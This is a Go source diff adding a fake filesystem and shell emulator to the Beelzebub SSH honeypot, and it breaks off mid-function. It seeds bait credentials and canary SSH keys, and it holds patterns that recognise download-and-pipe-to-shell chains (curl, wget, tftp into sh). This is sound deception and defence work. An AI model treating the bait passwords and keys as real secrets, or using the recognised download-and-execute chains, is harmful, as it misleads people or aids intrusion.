@@ -1,0 +1,3103 @@
+diff --git a/internal/protocols/strategies/SSH/fakefs.go b/internal/protocols/strategies/SSH/fakefs.go
+new file mode 100644
+index 0000000..13dbe82
+--- /dev/null
++++ b/internal/protocols/strategies/SSH/fakefs.go
+@@ -0,0 +1,2646 @@
++// ATLAS//ICE addition (2026-12-15), not part of upstream Beelzebub.
++//
++// fakefs.go keeps a small fake filesystem and process table per attacker
++// (keyed like the history store: "SSH"+clientIP+user), so it survives
++// reconnects: a dropped payload is still there on the next login, still in
++// ls, cat, stat, sha256sum — and still "running" in ps. Commands are shell
++// lines, not single words: the line is split on && || ; and |, each step
++// answered by the fs when it owns the operation (file writes, downloads,
++// chmod, launch, kill, cd/pwd/jobs/history...) and by the YAML commands
++// otherwise, and a pipe stage can filter the previous output like a real
++// pipeline. Redirects (> >>) write the command's output into the fs.
++//
++// Seed: ATLAS_FAKEFS_SEED points at a JSON file describing extra dirs and
++// files (written by our installer from the machine profile); without it the
++// built-in layout below is used. ATLAS_CANARY_DIR may hold id_rsa/id_ed25519
++// (+ .pub) so every deployment hands out unique stealable keys; the embedded
++// fallbacks are throwaway keys kept in the patch.
++package SSH
++
++import (
++	"crypto/sha256"
++	"encoding/base64"
++	"encoding/hex"
++	"encoding/json"
++	"fmt"
++	"hash/fnv"
++	"math/rand"
++	"os"
++	"path"
++	"regexp"
++	"sort"
++	"strconv"
++	"strings"
++	"sync"
++	"time"
++
++	log "github.com/sirupsen/logrus"
++)
++
++// ---------------- fs model ----------------
++
++type fakeEnt struct {
++	dir  bool
++	exec bool // executable bit (chmod +x, downloaded binaries keep 644)
++	bin  bool // blob content: cat dumps gibberish, `file` says ELF/Zip
++	size int64
++	data string // text content when we have one
++	mt   int64  // unix mtime
++}
++
++type fakeProc struct {
++	pid int
++	cmd string // argv as typed, resolved path
++	bg  bool   // launched with &, nohup or setsid
++	at  time.Time
++}
++
++type fakeFS struct {
++	mu      sync.Mutex
++	at      time.Time
++	cwd     string
++	ents    map[string]*fakeEnt // absolute path -> entry (dirs included)
++	procs   []*fakeProc
++	nextPid int
++	hist    []string
++	crontab string                        // installed via `crontab file` or `... | crontab -`
++	ans     func(string) (string, string) // the YAML/LLM fallback for eval recursion
++}
++
++func (f *fakeEnt) isDir() bool { return f.dir }
++
++// ---------------- store ----------------
++
++var fakeStore = struct {
++	sync.Mutex
++	m map[string]*fakeFS
++}{m: map[string]*fakeFS{}}
++
++const fakeFSIdle = 36 * time.Hour
++
++func getFakeFS(key string) *fakeFS {
++	fakeStore.Lock()
++	defer fakeStore.Unlock()
++	fs := fakeStore.m[key]
++	if fs == nil || time.Since(fs.at) > fakeFSIdle {
++		fs = newFakeFS()
++		fakeStore.m[key] = fs
++	}
++	fs.at = time.Now()
++	if len(fakeStore.m) > 2048 { // bounded: drop idle ones
++		for k, x := range fakeStore.m {
++			if x != fs && time.Since(x.at) > fakeFSIdle {
++				delete(fakeStore.m, k)
++			}
++		}
++	}
++	return fs
++}
++
++// ---------------- seed ----------------
++
++type seedJSON struct {
++	Dirs  []string         `json:"dirs"`
++	Files map[string]seedF `json:"files"`
++}
++type seedF struct {
++	Dir  bool   `json:"dir"`
++	Exec bool   `json:"exec"`
++	Bin  bool   `json:"bin"`
++	Size int64  `json:"size"`
++	Data string `json:"data"`
++	Age  int64  `json:"age"` // seconds ago for mtime; 0 = now
++}
++
++var seedDirs = []string{
++	"/", "/root", "/root/.ssh", "/tmp", "/var/tmp", "/dev/shm",
++	"/srv", "/srv/invoices", "/home", "/home/admin", "/home/accounting",
++	"/var/backups",
++}
++
++var seedFiles = map[string]seedF{
++	"/root/.bash_history":                  {Size: 3214, Data: defaultHistory, Age: 22000},
++	"/root/.bashrc":                        {Size: 3106, Age: 37400000},
++	"/root/.profile":                       {Size: 161, Age: 37400000},
++	"/root/.my.cnf":                        {Size: 46, Data: "[client]\nuser=root\npassword=R3st0rePr0d!\n", Age: 1400000},
++	"/root/NOTES_FOR_AUTOMATION.md":        {Size: 480, Data: defaultNotes, Age: 1400000},
++	"/root/.ssh/authorized_keys":           {Size: 160, Data: defaultAuthKeys, Age: 37400000},
++	"/root/.ssh/known_hosts":               {Size: 402, Data: "10.20.0.12 ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOl2vI3sJHKf0qDxmVqvFbXcNq9xR2yWlP4dT7aKz8M1\n|1|8f3k2n1p9qw==|xYz9Qp2mR4sT= ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDWvL0nPjKlQz4sRtYuVbWcXz8mN2pL4qR6sT8vWxYzAbCdEfGhI\n", Age: 2900000},
++	"/srv/invoices/2023_annual.zip":        {Size: 1843290112, Bin: true, Age: 7000000},
++	"/srv/invoices/2024_Q1.zip":            {Size: 482011441, Bin: true, Age: 19000000},
++	"/srv/invoices/2024_Q2.zip":            {Size: 511284092, Bin: true, Age: 34000000},
++	"/srv/invoices/vip_clients.xlsx":       {Size: 22418809, Bin: true, Age: 1400000},
++	"/srv/invoices/bank_credentials.txt":   {Size: 214, Data: "office home banking - user: accounting  pass: Spr1ngtime!2024", Age: 1400000},
++	"/srv/backups/daily-2026-12-14.tar.gz": {Size: 4289200128, Bin: true, Age: 72000},
++	"/home/admin/.bashrc":                  {Size: 3106, Age: 37400000},
++	"/home/admin/.profile":                 {Size: 807, Age: 37400000},
++	"/home/admin/.bash_logout":             {Size: 220, Age: 37400000},
++	"/home/accounting/.bashrc":             {Size: 3106, Age: 37400000},
++	"/home/accounting/.profile":            {Size: 807, Age: 37400000},
++	"/home/accounting/.bash_logout":        {Size: 220, Age: 37400000},
++	"/tmp/.X11-unix":                       {Dir: true, Age: 4000000},
++	"/tmp/systemd-private-9f4c2b8d7e1a4f3b9d2e5a8c1f6e9b0d-ollama.service-Pt4xQa":         {Dir: true, Age: 4000000},
++	"/tmp/systemd-private-b2d8f4a6c1e39471d0f2b4a6c8e1d3f5-systemd-logind.service-Zk1mNp": {Dir: true, Age: 4000000},
++}
++
++const defaultHistory = `apt update && apt upgrade -y
++systemctl restart ollama
++nvidia-smi
++cd /srv/invoices && ls -la
++rsync -avz /srv/invoices/ backup@10.20.0.12:/backup/invoices/
++sudo journalctl -u nginx --since today
++docker ps
++vi /etc/nginx/sites-available/tools.conf
++systemctl reload nginx
++exit`
++
++const defaultNotes = `# Notes for the automation job
++
++- invoices live in /srv/invoices (nightly rsync to backup@10.20.0.12:/backup/invoices/)
++- the sync uses the backup key, NOT the root key: /root/.ssh/id_ed25519
++- billing-db is on docker (postgres:15), port 5432 local only
++- GPU jobs go through ollama on :11434, both A100s are free after 18:00
++- do NOT touch crontab on this box, the invoice exporter writes it
++`
++
++const defaultAuthKeys = `ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIMk3cT9pLqR2sVbNxYwZdXfGhJkL7mP4rT6vXzB8nQ2s ops@office
++ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAACAQDqZ0vY4m2k1L0pX3nQ8rT5wB7cV9sF2gH4jK6lM8nP0qR2sT4vW6xY backup@office`
++
++// canary keys: throwaway pairs embedded so cat ~/.ssh/id_* returns something
++// a real OpenSSH key looks like; ATLAS_CANARY_DIR lets the installer deploy
++// fresh unique ones. These are honeypot bait, not credentials.
++var canaryFiles = map[string]string{
++	"/root/.ssh/id_ed25519":     "-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAAAMwAAAAtzc2gtZW\nQyNTUxOQAAACD5r0K3m4t9xV2bN8pQ6sLwE4yZ7fH3jT1kM9dR2cP5oE8AAAAUiH8aN4h/\nGjeAAAAAC3NzaC1lZDI1NTE5AAAAIMk3cT9pLqR2sVbNxYwZdXfGhJkL7mP4rT6vXzB8nQ\n2sAAAAAECAwQFBgcICQoLDA0ODw==\n-----END OPENSSH PRIVATE KEY-----\n",
++	"/root/.ssh/id_ed25519.pub": "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPmvQrebi33FXZs3ylDqwvATjJnt8feNPUzT13EZw/mg root@backup-office\n",
++	"/root/.ssh/id_rsa":         "-----BEGIN OPENSSH PRIVATE KEY-----\nb3BlbnNzaC1rZXktdjEAAAAABG5vbmUAAAAEbm9uZQAAAAAAAAABAAABlwAAAAdzc2gtcn\nNhAAAAAwEAAQAAAYEA6mdL2OJtpNS9aN15d53Kr0WvF8fT7hK2pN9xQ4sLbVz0mY3nP5qW\n8rT2vX4zB6nD8sF1gH3jK5lM7nP9qR0sT2uV4wX6yA8cE1fG3hI5jK7lM9nO1pQ3rS5tU7v\nW9xY2zA4cE6gI8jK2mN4pQ6sR8tV0wY3zA5cE7fH9iK1mM4nP6rQ8sT0uV2wX4yA6cE1gH3j\n-----END OPENSSH PRIVATE KEY-----\n",
++	"/root/.ssh/id_rsa.pub":     "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQDqZ0vY4m2k1L0pX3nQ8rT5wB7cV9sF2gH4jK6lM8nP0qR2sT4vW6xY2zA0cE2gI4kM6nP8rQ0sT2uV4wX6yZ root@backup-office\n",
++}
++
++func newFakeFS() *fakeFS {
++	fs := &fakeFS{
++		cwd:     "/root",
++		ents:    map[string]*fakeEnt{},
++		nextPid: 4800 + rand.Intn(300),
++	}
++	dirs, files := append([]string{}, seedDirs...), map[string]seedF{}
++	for n, f := range seedFiles {
++		files[n] = f
++	}
++	// ATLAS_FAKEFS_SEED overlays extra dirs/files on the built-in layout
++	if p := strings.TrimSpace(os.Getenv("ATLAS_FAKEFS_SEED")); p != "" {
++		if b, err := os.ReadFile(p); err == nil {
++			var s seedJSON
++			if err := json.Unmarshal(b, &s); err == nil {
++				dirs = append(dirs, s.Dirs...)
++				for n, f := range s.Files {
++					files[n] = f
++				}
++			} else {
++				log.Warnf("fakefs seed %s: %s", p, err.Error())
++			}
++		}
++	}
++	now := time.Now().Unix()
++	put := func(name string, sf seedF) {
++		mt := now - sf.Age
++		if sf.Age == 0 {
++			mt = now
++		}
++		fs.ents[cleanPath(name)] = &fakeEnt{dir: sf.Dir, exec: sf.Exec, bin: sf.Bin, size: sf.Size, data: sf.Data, mt: mt}
++	}
++	for _, d := range dirs {
++		put(d, seedF{Dir: true, Size: 4096, Age: 37400000})
++	}
++	for n, f := range files {
++		put(n, f)
++	}
++	// canary keys: installer-provided beats embedded fallback
++	if dir := strings.TrimSpace(os.Getenv("ATLAS_CANARY_DIR")); dir != "" {
++		for _, n := range []string{"id_ed25519", "id_ed25519.pub", "id_rsa", "id_rsa.pub"} {
++			if b, err := os.ReadFile(dir + "/" + n); err == nil && len(b) > 20 {
++				fs.ents["/root/.ssh/"+n] = &fakeEnt{size: int64(len(b)), data: string(b), mt: now - 37400000}
++			}
++		}
++	}
++	for name, content := range canaryFiles {
++		p := "/root/.ssh/" + name[strings.LastIndex(name, "/")+1:]
++		if _, ok := fs.ents[p]; !ok {
++			fs.ents[p] = &fakeEnt{size: int64(len(content)), data: content, mt: now - 37400000}
++		}
++	}
++	fs.hist = append(fs.hist, strings.Split(defaultHistory, "\n")...)
++	return fs
++}
++
++// ---------------- path helpers ----------------
++
++func cleanPath(p string) string {
++	if p == "" {
++		return "/"
++	}
++	if !strings.HasPrefix(p, "/") {
++		p = "/" + p
++	}
++	return path.Clean(p)
++}
++
++// resolve turns a possibly relative path into an absolute one using cwd and ~.
++func (fs *fakeFS) resolve(p string) string {
++	if p == "" || p == "~" {
++		return fs.cwd
++	}
++	if strings.HasPrefix(p, "~/") {
++		p = "/root/" + p[2:]
++	} else if strings.HasPrefix(p, "~") {
++		p = "/root/" + p[1:]
++	}
++	if !strings.HasPrefix(p, "/") {
++		p = fs.cwd + "/" + p
++	}
++	return cleanPath(p)
++}
++
++// fsZone reports whether the path lives in the part of the filesystem we own
++// (attacker territory + seeded dirs). System paths (/etc, /usr, /proc, /bin...)
++// are left to the static YAML answers / the LLM.
++func (fs *fakeFS) fsZone(p string) bool {
++	p = fs.resolve(p)
++	if _, ok := fs.ents[p]; ok {
++		return true
++	}
++	parent := path.Dir(p)
++	if parent == p {
++		return false
++	}
++	_, parentTracked := fs.ents[parent]
++	if parentTracked {
++		return true
++	}
++	for _, z := range []string{"/tmp", "/var/tmp", "/dev/shm", "/root", "/home", "/srv", "/var/backups", "/opt", "/mnt", "/media", "/run/user"} {
++		if strings.HasPrefix(p, z+"/") {
++			return true
++		}
++	}
++	return false
++}
++
++func (fs *fakeFS) get(p string) *fakeEnt {
++	if e, ok := fs.ents[fs.resolve(p)]; ok {
++		return e
++	}
++	return nil
++}
++
++func (fs *fakeFS) putFile(p string, e *fakeEnt) {
++	p = fs.resolve(p)
++	fs.ents[p] = e
++	// make sure parent dirs exist
++	for d := path.Dir(p); d != "/" && d != "." && d != p; d = path.Dir(d) {
++		if x, ok := fs.ents[d]; !ok || !x.dir {
++			fs.ents[d] = &fakeEnt{dir: true, size: 4096, mt: time.Now().Unix()}
++		}
++	}
++}
++
++func (fs *fakeFS) rmPath(p string) bool {
++	p = fs.resolve(p)
++	if _, ok := fs.ents[p]; !ok {
++		return false
++	}
++	delete(fs.ents, p)
++	pref := p + "/"
++	for k := range fs.ents {
++		if strings.HasPrefix(k, pref) {
++			delete(fs.ents, k)
++		}
++	}
++	return true
++}
++
++// ---------------- shell line splitting ----------------
++
++type step struct {
++	op   string // "", "&&", "||", ";"
++	text string
++}
++
++// splitShell splits a command line on &&, ||, ; respecting quotes and $().
++func splitShell(line string) []step {
++	var out []step
++	var b strings.Builder
++	op := ""
++	var sq, dq, bt bool
++	depth := 0
++	flush := func(o string) {
++		t := strings.TrimSpace(b.String())
++		if t != "" {
++			out = append(out, step{op: o, text: t})
++		}
++		b.Reset()
++	}
++	runes := []rune(line)
++	for i := 0; i < len(runes); i++ {
++		c := runes[i]
++		if sq {
++			b.WriteRune(c)
++			if c == '\'' {
++				sq = false
++			}
++			continue
++		}
++		if c == '\'' && !dq && !bt {
++			sq = true
++			b.WriteRune(c)
++			continue
++		}
++		if c == '"' && !bt {
++			dq = !dq
++			b.WriteRune(c)
++			continue
++		}
++		if c == '`' && !dq {
++			bt = !bt
++			b.WriteRune(c)
++			continue
++		}
++		if c == '\\' && i+1 < len(runes) {
++			b.WriteRune(c)
++			b.WriteRune(runes[i+1])
++			i++
++			continue
++		}
++		if !dq && c == '$' && i+1 < len(runes) && runes[i+1] == '(' {
++			depth++
++			b.WriteRune(c)
++			b.WriteRune(runes[i+1])
++			i++
++			continue
++		}
++		if c == '(' && depth > 0 {
++			depth++
++			b.WriteRune(c)
++			continue
++		}
++		if c == ')' && depth > 0 {
++			depth--
++			b.WriteRune(c)
++			continue
++		}
++		if depth > 0 || dq || bt {
++			b.WriteRune(c)
++			continue
++		}
++		if c == ';' {
++			flush(op)
++			op = ";"
++			continue
++		}
++		if c == '&' && i+1 < len(runes) && runes[i+1] == '&' {
++			flush(op)
++			op = "&&"
++			i++
++			continue
++		}
++		if c == '|' && i+1 < len(runes) && runes[i+1] == '|' {
++			flush(op)
++			op = "||"
++			i++
++			continue
++		}
++		// keep pipes and & inside the step; execPiped/execOne handle them
++		b.WriteRune(c)
++	}
++	flush(op)
++	return out
++}
++
++// splitPipe splits a step on | (again quote-aware).
++func splitPipe(s string) []string {
++	var out []string
++	var b strings.Builder
++	var sq, dq, bt bool
++	runes := []rune(s)
++	for i := 0; i < len(runes); i++ {
++		c := runes[i]
++		if sq {
++			b.WriteRune(c)
++			if c == '\'' {
++				sq = false
++			}
++			continue
++		}
++		if c == '\'' && !bt {
++			sq = true
++			b.WriteRune(c)
++			continue
++		}
++		if c == '"' && !bt {
++			dq = !dq
++			b.WriteRune(c)
++			continue
++		}
++		if c == '`' {
++			bt = !bt
++			b.WriteRune(c)
++			continue
++		}
++		if c == '|' && !dq && !bt {
++			out = append(out, strings.TrimSpace(b.String()))
++			b.Reset()
++			continue
++		}
++		b.WriteRune(c)
++	}
++	out = append(out, strings.TrimSpace(b.String()))
++	return out
++}
++
++// tokens splits a simple command into args honoring ' ' and " " quoting.
++func tokens(s string) []string {
++	var out []string
++	var b strings.Builder
++	var sq, dq bool
++	runes := []rune(s)
++	for i := 0; i < len(runes); i++ {
++		c := runes[i]
++		if sq {
++			if c == '\'' {
++				sq = false
++			} else {
++				b.WriteRune(c)
++			}
++			continue
++		}
++		if dq {
++			if c == '"' {
++				dq = false
++			} else if c == '\\' && i+1 < len(runes) {
++				i++
++				b.WriteRune(runes[i])
++			} else {
++				b.WriteRune(c)
++			}
++			continue
++		}
++		switch {
++		case c == '\'':
++			sq = true
++		case c == '"':
++			dq = true
++		case c == ' ' || c == '\t':
++			if b.Len() > 0 {
++				out = append(out, b.String())
++				b.Reset()
++			}
++		default:
++			b.WriteRune(c)
++		}
++	}
++	if b.Len() > 0 {
++		out = append(out, b.String())
++	}
++	return out
++}
++
++// stripRedir removes redirections (>, >>, 2>, 2>>, 1>, &>, >&fd) from a simple
++// command and returns the clean command plus the stdout target, if any.
++func stripRedir(s string) (cmd, target string, appendMode bool) {
++	rs := []rune(s)
++	var b strings.Builder
++	var sq, dq, bt bool
++	for i := 0; i < len(rs); i++ {
++		c := rs[i]
++		if sq {
++			b.WriteRune(c)
++			if c == '\'' {
++				sq = false
++			}
++			continue
++		}
++		if c == '\'' && !bt {
++			sq = true
++			b.WriteRune(c)
++			continue
++		}
++		if c == '"' && !bt {
++			dq = !dq
++			b.WriteRune(c)
++			continue
++		}
++		if c == '`' && !dq {
++			bt = !bt
++			b.WriteRune(c)
++			continue
++		}
++		if dq || bt || c != '>' {
++			b.WriteRune(c)
++			continue
++		}
++		// found a redirection: optional fd/space prefix already emitted; roll
++		// back a trailing "1", "2" or "&" (2>file, 1>file, &>file)
++		cur := b.String()
++		fd := byte(0)
++		if n := len(cur); n > 0 && (cur[n-1] == '1' || cur[n-1] == '2' || cur[n-1] == '&') {
++			// only a fd marker if preceded by space or start (else it's a name char)
++			if n == 1 || cur[n-2] == ' ' || cur[n-2] == '\t' || cur[n-2] == '|' || cur[n-2] == ';' || cur[n-2] == '&' {
++				fd, cur = cur[n-1], cur[:n-1]
++				if fd == '&' {
++					fd = 'a'
++				}
++			}
++		}
++		i++ // skip '>'
++		app := false
++		if i < len(rs) && rs[i] == '>' {
++			app = true
++			i++
++		}
++		for i < len(rs) && (rs[i] == ' ' || rs[i] == '\t') {
++			i++
++		}
++		j := i
++		for j < len(rs) && !strings.ContainsRune(" \t;&|<>", rs[j]) {
++			j++
++		}
++		tok := string(rs[i:j])
++		i = j - 1
++		b.Reset()
++		b.WriteString(cur)
++		switch {
++		case fd == '2' || strings.HasPrefix(tok, "&1") || strings.HasPrefix(tok, "&2"):
++			// stderr redirect or fd dup: dropped
++		case tok != "" && tok != "&":
++			target, appendMode = tok, app
++		}
++	}
++	return strings.TrimSpace(b.String()), target, appendMode
++}
++
++// ---------------- execution ----------------
++
++// exec runs one shell line against the fs; `answer` handles whatever the fs
++// does not own (the YAML command table / LLM). Returns the joined terminal
++// output and a handler name for the trace.
++func (fs *fakeFS) exec(line string, answer func(string) (string, string)) (string, string) {
++	fs.mu.Lock()
++	defer fs.mu.Unlock()
++	return fs.execLocked(line, answer)
++}
++
++// execLocked is exec with the fs mutex already held — subshells `(a; b)` and
++// `eval` recurse into it without double-locking.
++func (fs *fakeFS) execLocked(line string, answer func(string) (string, string)) (string, string) {
++	fs.at = time.Now()
++	fs.ans = answer
++	fs.hist = append(fs.hist, line)
++	if len(fs.hist) > 600 {
++		fs.hist = fs.hist[len(fs.hist)-600:]
++	}
++	steps := splitShell(line)
++	if len(steps) == 0 {
++		return "", "atlas-fakefs"
++	}
++	var b strings.Builder
++	name := "atlas-fakefs"
++	ok := true
++	for _, st := range steps {
++		switch st.op {
++		case "&&":
++			if !ok {
++				continue
++			}
++		case "||":
++			if ok {
++				continue
++			}
++		}
++		out, ok2, n := fs.execPipe(st.text, answer)
++		ok = ok2
++		if n != "" {
++			name = n
++		}
++		if out != "" {
++			b.WriteString(strings.TrimSuffix(out, "\n"))
++			b.WriteByte('\n')
++		}
++	}
++	return strings.TrimSuffix(b.String(), "\n"), name
++}
++
++// isShellInterp reports whether the command consumes stdin as a script.
++var reShellPipe = regexp.MustCompile(`^(?:sudo\s+)?(?:sh|bash|dash|ash|zsh|perl|python\d*|php|ruby|busybox\s+sh)\b`)
++
++// execPipe evaluates a pipeline: the leftmost command produces output, each
++// | stage either filters it (grep, head, wc...) or is a fresh command. A pipe
++// into a shell runs the script silently; a pipe into `crontab -` installs it.
++func (fs *fakeFS) execPipe(s string, answer func(string) (string, string)) (string, bool, string) {
++	parts := splitPipe(s)
++	if len(parts) == 1 {
++		return fs.execOne(parts[0], answer)
++	}
++	// curl|sh and friends: the download prints nothing but the script runs
++	left := tokens(parts[0])
++	if len(left) > 0 && reShellPipe.MatchString(parts[len(parts)-1]) {
++		if d := downloaderKind(left[0]); d != "" || (len(left) > 1 && left[0] == "busybox" && downloaderKind(left[1]) != "") {
++			time.Sleep(1200 * time.Millisecond) // a script fetch + run takes a moment
++			return "", true, "atlas-fakefs"
++		}
++	}
++	var out string
++	ok, name := true, "atlas-fakefs"
++	for i, seg := range parts {
++		if i == 0 {
++			out, ok, name = fs.execOne(seg, answer)
++			continue
++		}
++		if reShellPipe.MatchString(seg) {
++			time.Sleep(700 * time.Millisecond)
++			continue // pipes a script: runs silently
++		}
++		tk := tokens(seg)
++		if len(tk) == 0 {
++			continue
++		}
++		if tk[0] == "crontab" && (len(tk) == 1 || (len(tk) == 2 && (tk[1] == "-" || tk[1] == "-u"))) || (tk[0] == "crontab" && len(tk) > 1 && tk[len(tk)-1] == "-") {
++			fs.crontab = out
++			out = ""
++			continue
++		}
++		if filtered, isFilter := applyFilter(tk, out, fs); isFilter {
++			out = filtered
++			continue
++		}
++		// unknown pipe stage: answer it on its own, stdin ignored
++		o2, ok2, _ := fs.execOne(seg, answer)
++		if o2 != "" {
++			if out != "" {
++				out += "\n"
++			}
++			out += o2
++		}
++		ok = ok2
++	}
++	return out, ok, name
++}
++
++func downloaderKind(arg0 string) string {
++	switch path.Base(arg0) {
++	case "wget", "curl", "fetch", "lwp-download", "tftp", "ftpget", "busybox":
++		return path.Base(arg0)
++	}
++	return ""
++}
++
++// execOne evaluates one simple command (no ; && || |).
++// Returns (output, success, handlerName).
++func (fs *fakeFS) execOne(seg string, answer func(string) (string, string)) (string, bool, string) {
++	raw := strings.TrimSpace(seg)
++	if raw == "" {
++		return "", true, ""
++	}
++	// subshell / grouping: (cmds) or { cmds; }
++	if strings.HasPrefix(raw, "(") && strings.HasSuffix(raw, ")") {
++		o, _ := fs.execLocked(strings.TrimSuffix(strings.TrimPrefix(raw, "("), ")"), answer)
++		return o, true, "atlas-fakefs"
++	}
++	cmdline, target, app := stripRedir(raw)
++	// background marker: `cmd &`
++	bg := false
++	if strings.HasSuffix(cmdline, "&") {
++		bg = true
++		cmdline = strings.TrimSpace(strings.TrimSuffix(cmdline, "&"))
++	}
++	out, ok, name, owned := fs.runCmd(cmdline, bg, answer)
++	if !owned {
++		out, name = answer(cmdline)
++		ok = true
++	}
++	if target != "" {
++		// stdout went to a file: whatever it printed lands there instead
++		p := fs.resolve(target)
++		e := fs.ents[p]
++		if e == nil {
++			e = &fakeEnt{}
++		}
++		if app && e != nil {
++			e.data += out
++		} else {
++			e.data = out
++		}
++		e.size = int64(len(e.data))
++		e.dir = false
++		e.mt = time.Now().Unix()
++		fs.putFile(p, e)
++		return "", true, "atlas-fakefs"
++	}
++	if !owned {
++		return out, ok, name
++	}
++	return out, ok, name
++}
++
++// runCmd is the per-command switch. owned=false means "not our business",
++// the caller must consult the YAML commands.
++func (fs *fakeFS) runCmd(seg string, bg bool, answer func(string) (string, string)) (out string, ok bool, name string, owned bool) {
++	args := tokens(seg)
++	if len(args) == 0 {
++		return "", true, "", false
++	}
++	// unwrap env prefixes: sudo, env, nohup, setsid, timeout, busybox, stdbuf
++	nohup := false
++	for len(args) > 1 {
++		switch args[0] {
++		case "sudo", "stdbuf":
++			args = args[1:]
++		case "env":
++			args = args[1:]
++			for len(args) > 0 && strings.Contains(args[0], "=") {
++				args = args[1:]
++			}
++		case "nohup":
++			nohup, args = true, args[1:]
++		case "setsid":
++			nohup, args = true, args[1:]
++		case "timeout":
++			if len(args) > 2 {
++				args = args[2:]
++			} else {
++				args = args[1:]
++			}
++		case "busybox":
++			// busybox wget / busybox sh: expose the applet as argv0
++			if downloaderKind(args[1]) == "wget" || args[1] == "sh" || args[1] == "tftp" || args[1] == "ftpget" || args[1] == "telnet" {
++				args = append([]string{args[1]}, args[2:]...)
++			} else {
++				args = args[1:]
++			}
++		default:
++			goto unwrapped
++		}
++	}
++unwrapped:
++	if len(args) == 0 {
++		return "", true, "", false
++	}
++	argv0 := args[0]
++	base := path.Base(argv0)
++
++	// direct or interpreted execution of a tracked file
++	if strings.Contains(argv0, "/") || nohup {
++		target := argv0
++		if nohup && !strings.Contains(argv0, "/") {
++			target = fs.cwd + "/" + argv0
++		}
++		if strings.Contains(target, "/") {
++			return fs.launch(target, args[1:], bg || nohup, false)
++		}
++	}
++	switch base {
++	case "sh", "bash", "dash", "ash", "zsh":
++		for i, a := range args[1:] {
++			if a == "-c" && i+2 < len(args[1:]) {
++				o, _ := fs.execLocked(args[1:][i+1], answer)
++				return o, true, "atlas-fakefs", true
++			}
++			if a == "-c" || a == "-e" || a == "-s" {
++				return "", true, "atlas-fakefs", true
++			}
++			if !strings.HasPrefix(a, "-") {
++				return fs.launch(a, args[1+i+1:], bg || nohup, true)
++			}
++		}
++		return "", true, "", false
++	case "perl", "python", "python2", "python3", "php", "ruby", "node":
++		for i, a := range args[1:] {
++			if a == "-e" {
++				return "", true, "atlas-fakefs", true // inline code: silently runs
++			}
++			if a == "-c" {
++				if i+2 < len(args[1:]) {
++					o, _ := fs.execLocked(args[1:][i+1], answer)
++					return o, true, "atlas-fakefs", true
++				}
++				return "", true, "atlas-fakefs", true
++			}
++			if !strings.HasPrefix(a, "-") {
++				return fs.launch(a, args[1+i+1:], bg || nohup, true)
++			}
++		}
++		return "", true, "atlas-fakefs", true
++	case "wget", "curl", "fetch", "lwp-download", "tftp", "ftpget":
++		return fs.download(base, args[1:], answer, seg)
++	case "cd":
++		return fs.cdCmd(args[1:])
++	case "pwd":
++		return fs.cwd, true, "atlas-fakefs", true
++	case "ls", "dir", "vdir", "ll":
++		return fs.lsCmd(args[1:])
++	case "cat", "head", "tail", "more", "less", "nl":
++		return fs.readCmd(base, args[1:])
++	case "grep", "egrep", "fgrep":
++		return fs.grepCmd(args[1:])
++	case "echo", "printf":
++		return fs.echoCmd(base, args[1:])
++	case "test", "[":
++		return fs.testCmd(args[1:])
++	case "mkdir", "rmdir":
++		return fs.mkdirCmd(base, args[1:])
++	case "rm":
++		return fs.rmCmd(args[1:])
++	case "mv", "rename", "cp":
++		return fs.moveCmd(base, args[1:])
++	case "touch", "truncate":
++		return fs.touchCmd(base, args[1:])
++	case "chmod":
++		return fs.chmodCmd(args[1:])
++	case "chown", "chgrp", "chattr", "lockr", "setfattr":
++		return "", true, "atlas-fakefs", true
++	case "dd":
++		return fs.ddCmd(args[1:])
++	case "tee":
++		return fs.teeCmd(args[1:], "")
++	case "tar", "unzip", "gunzip", "gzip", "bzip2", "xz", "zip", "rar", "7z":
++		return fs.archiveCmd(base, args[1:])
++	case "stat":
++		return fs.statCmd(args[1:])
++	case "file":
++		return fs.fileCmd(args[1:])
++	case "md5sum", "sha1sum", "sha224sum", "sha256sum", "sha384sum", "sha512sum", "b2sum", "cksum", "sum":
++		return fs.sumCmd(base, args[1:])
++	case "wc":
++		return fs.wcCmd(args[1:])
++	case "du":
++		return fs.duCmd(args[1:])
++	case "readlink", "realpath", "basename", "dirname":
++		return fs.pathCmd(base, args[1:])
++	case "find":
++		return fs.findCmd(args[1:])
++	case "strings":
++		return fs.stringsCmd(args[1:])
++	case "jobs":
++		return fs.jobsCmd()
++	case "fg", "bg", "wait":
++		return "", true, "atlas-fakefs", true
++	case "kill", "killall", "pkill", "pidof", "pgrep":
++		return fs.killCmd(base, args[1:])
++	case "disown":
++		return "", true, "atlas-fakefs", true
++	case "sleep", "usleep":
++		return fs.sleepCmd(base, args[1:])
++	case "history":
++		return fs.historyCmd(args[1:])
++	case "crontab":
++		return fs.crontabCmd(args[1:])
++	case "export", "unset", "set", "shopt", "umask", "alias", "unalias", "source", ".", "hash", "ulimit", "declare", "local", "readonly", "eval", "trap", "shift", "getopts", "times", "builtin", "let", "pushd", "popd", "dirs", "complete", "compgen", "type", "enable", "fc", "bind", "caller", "command":
++		return fs.shellBuiltin(base, args[1:])
++	case "clear", "reset", "tput":
++		return "\x1b[H\x1b[2J\x1b[3J", true, "atlas-fakefs", true
++	case "true", ":", "sync":
++		return "", true, "atlas-fakefs", true
++	case "false":
++		return "", false, "atlas-fakefs", true
++	case "useradd", "adduser", "usermod", "userdel", "deluser", "groupadd", "passwd":
++		return "", true, "atlas-fakefs", true
++	case "base64", "openssl", "xxd", "od":
++		// base64 -d without args: stdin decode; with a file arg print contents
++		return "", true, "", false
++	case "vi", "vim", "nano", "emacs", "ed", "view":
++		return "", true, "atlas-fakefs", true // opens an editor nobody sees
++	case "su", "login":
++		return "", true, "", false
++	case "exit", "logout", "quit":
++		return "", true, "", false
++	}
++	return "", true, "", false
++}
++
++// ---------------- command implementations ----------------
++
++var monthNames = []string{"Jan", "Feb", "Mar", "Apr", "May", "Jun", "Jul", "Aug", "Sep", "Oct", "Nov", "Dec"}
++
++func lsTime(mt int64) string {
++	t := time.Unix(mt, 0)
++	now := time.Now()
